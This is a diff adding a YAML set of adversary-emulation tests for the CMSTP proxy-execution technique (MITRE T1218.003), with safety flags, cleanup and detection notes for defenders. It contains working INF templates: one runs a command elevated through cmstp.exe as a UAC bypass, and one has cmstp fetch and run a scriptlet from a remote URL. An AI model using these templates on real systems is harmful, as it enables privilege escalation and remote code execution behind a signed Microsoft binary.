@@ -1,0 +1,138 @@
+attack_technique: T1218.003
+display_name: 'System Binary Proxy Execution: CMSTP'
+tactics:
+  - stealth
+description: Adversaries use the Connection Manager Profile Installer (cmstp.exe) with crafted INF files to load
+  scriptlets and DLLs or run commands elevated, under a signed Microsoft binary.
+defenses:
+  - Blocking cmstp.exe where Connection Manager is not used.
+  - Alerting on cmstp.exe loading scrobj.dll or starting processes.
+tests:
+  - id: 1025fc24-0d69-4740-9166-e76225d1dd26
+    name: cmstp.exe /au INF that runs a command elevated (guided)
+    description: Guides you through installing an INF with cmstp.exe /au whose RunPreSetupCommands section runs a
+      command; accepting cmstp's dialog runs it elevated without a UAC prompt.
+    source:
+      type: art
+      art_guid: 748cb4f6-2fb3-4e97-b7ad-b22635a09ab0
+      art_name: CMSTP Executing UAC Bypass
+      changes: Guided because cmstp shows a dialog someone must accept; the INF runs whoami /groups into a file instead
+        of opening an elevated cmd.exe window; cleanup steps delete both files.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    execute:
+      shell: manual
+      command: |-
+        As an administrator in a normal (not elevated) session:
+        1. Save this INF as %TEMP%\simtest-T1218.003-uac.inf:
+           [version]
+           Signature=$chicago$
+           AdvancedINF=2.5
+           [DefaultInstall]
+           RunPreSetupCommands=RunPreSetupCommandsSection
+           [RunPreSetupCommandsSection]
+           c:\windows\system32\cmd.exe /c whoami /groups > %TEMP%\simtest-T1218.003-uac.txt
+           taskkill /IM cmstp.exe /F
+           [Strings]
+           ServiceName="MalCorp"
+           ShortSvcName="malcorp"
+        2. Run: cmstp.exe /s %TEMP%\simtest-T1218.003-uac.inf /au and accept the dialog.
+        3. Open %TEMP%\simtest-T1218.003-uac.txt and check for 'High Mandatory Level'.
+        Press Enter when done, b if it was blocked, or s to skip.
+    success_criteria: whoami /groups shows High Mandatory Level without a UAC prompt, or the bypass is blocked (record
+      which).
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1218.003-uac.inf", "$env:TEMP\simtest-T1218.003-uac.txt" -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1218.003-uac.inf") -or (Test-Path "$env:TEMP\simtest-T1218.003-uac.txt"))
+        { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: cmstp.exe run with an INF from user or temp folders, especially with /s or /au, followed by scrobj.dll
+        network activity or child processes (cmd.exe, calc.exe).
+      false_positives: Connection Manager profiles are installed by IT with cmstp; ad hoc INF files are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1218/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.003/T1218.003.yaml
+
+  - id: 166bed6a-a12c-4dc3-8423-d28c19d42217
+    name: cmstp.exe runs a remote scriptlet through an INF
+    description: Installs an INF with cmstp.exe /s whose UnRegisterOCXs section points scrobj.dll at a scriptlet URL;
+      the scriptlet starts the calculator.
+    source:
+      type: art
+      art_guid: 34e63321-9683-496b-bbc1-7566bc55e624
+      art_name: CMSTP Executing Remote Scriptlet
+      changes: The INF is written by the test with the scriptlet URL pinned to ART's commit (ART's INF points at master);
+        success checks a calculator started; cleanup stops only calculators the test started and deletes the INF.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      scriptlet_url:
+        description: Scriptlet URL.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.003/src/T1218.003.sct
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.003-calc.txt"
+        @"
+        [version]
+        Signature=`$chicago`$
+        AdvancedINF=2.5
+
+        [DefaultInstall_SingleUser]
+        UnRegisterOCXs=UnRegisterOCXSection
+
+        [UnRegisterOCXSection]
+        %11%\scrobj.dll,NI,#{scriptlet_url}
+
+        [Strings]
+        AppAct = "SOFTWARE\Microsoft\Connection Manager"
+        ServiceName="Yay"
+        ShortSvcName="Yay"
+        "@ | Set-Content -Path "$env:TEMP\simtest-T1218.003.inf" -Encoding Ascii
+        cmstp.exe /s "$env:TEMP\simtest-T1218.003.inf"
+        $n = 0
+        for ($i = 0; $i -lt 20; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1218.003-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "no calculator started"; exit 1 }
+        exit 0
+    success_criteria: A calculator starts from the scriptlet.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.003-calc.txt" -ErrorAction SilentlyContinue)
+        if (Test-Path "$env:TEMP\simtest-T1218.003-calc.txt") { @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue }
+        Remove-Item "$env:TEMP\simtest-T1218.003.inf" -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1218.003.inf") { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1218.003-calc.txt") {
+          $before = @(Get-Content "$env:TEMP\simtest-T1218.003-calc.txt")
+          if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+          Remove-Item "$env:TEMP\simtest-T1218.003-calc.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: cmstp.exe run with an INF from user or temp folders, especially with /s or /au, followed by scrobj.dll
+        network activity or child processes (cmd.exe, calc.exe).
+      false_positives: Connection Manager profiles are installed by IT with cmstp; ad hoc INF files are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1218/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.003/T1218.003.yaml
